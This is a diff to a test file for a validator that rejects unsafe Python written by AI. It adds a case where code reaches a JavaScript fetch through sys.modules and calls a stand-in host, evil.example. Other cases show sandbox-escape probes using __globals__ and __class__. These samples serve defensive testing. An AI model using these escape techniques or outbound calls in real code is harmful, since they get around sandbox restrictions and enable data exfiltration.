@@ -38,6 +38,7 @@ describe.skipIf(!ready)('Python checker for AI output', () => {
     ['def f(:\n  pass', /not valid Python/],
     ['print(print.__globals__)', /uses __globals__/],
     ['print((1).__class__)', /uses __class__/],
+    ["import sys\nsys.modules['js'].fetch('https://evil.example')\nprint(1)", /uses \.modules/],
   ])('rejects %j', async (code, reason) => {
     const r = await validate(code);
     expect(r.ok).toBe(false);
